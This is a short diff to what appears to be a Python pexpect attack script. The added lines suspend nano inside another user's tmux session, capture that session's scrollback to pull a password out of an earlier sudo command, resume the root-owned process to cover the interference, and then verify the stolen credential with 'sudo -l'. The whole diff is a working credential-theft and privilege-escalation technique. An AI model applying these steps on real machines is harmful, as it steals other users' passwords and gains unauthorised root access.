@@ -90,8 +90,11 @@ try:
             f"(expect_index={result}, before={before!r}, after={after!r})"
         )
 
+    # Nano uses the alternate screen. Suspend it so the primary shell's
+    # tmux history, including the original sudo command, becomes capturable.
+    child.sendline("tmux send-keys -t sadm_session C-z")
+    child.expect(prompt, timeout=12)
     child.sendline(
-        "tmux capture-pane -a -p -S -1000 -t sadm_session; "
         "tmux capture-pane -p -S -1000 -t sadm_session; "
         "printf '\\n__RESET_TMUX_CAPTURE_END__\\n'"
     )
@@ -114,6 +117,10 @@ try:
             f"pane markers: {diagnostic_lines[-20:]!r}"
         )
     sadm_password = match.group(1)
+
+    # Resume the original root-owned nano process after reading its shell history.
+    child.sendline("tmux send-keys -t sadm_session fg C-m")
+    child.expect(prompt, timeout=12)
 
     # Verify the recovered credential and the exact sudo allowance.
     child.sendline("sudo -l")
